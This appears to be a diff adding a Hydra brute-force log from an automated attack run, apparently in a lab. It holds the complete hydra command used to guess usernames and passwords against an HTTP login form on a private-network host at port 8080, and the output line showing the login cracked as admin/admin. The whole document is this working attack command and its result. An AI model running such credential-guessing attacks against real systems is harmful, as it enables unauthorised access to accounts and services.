@@ -1,0 +1,2 @@
+# Hydra v9.8dev run at 2026-12-03 07:04:00 on 192.168.100.236 http-post-form (hydra -L /tmp/tmp.buDaaj3XVM -P /tmp/tmp.9Qf9QVZRWJ -s 8080 -f -o runs/attack/sa-c1-1-20261203T000347Z/hydra-20261203T000354Z.txt 192.168.100.236 http-post-form /login:username=^USER^&password=^PASS^:1=:F=Username atau password salah)
+[8080][http-post-form] host: 192.168.100.236   login: admin   password: admin
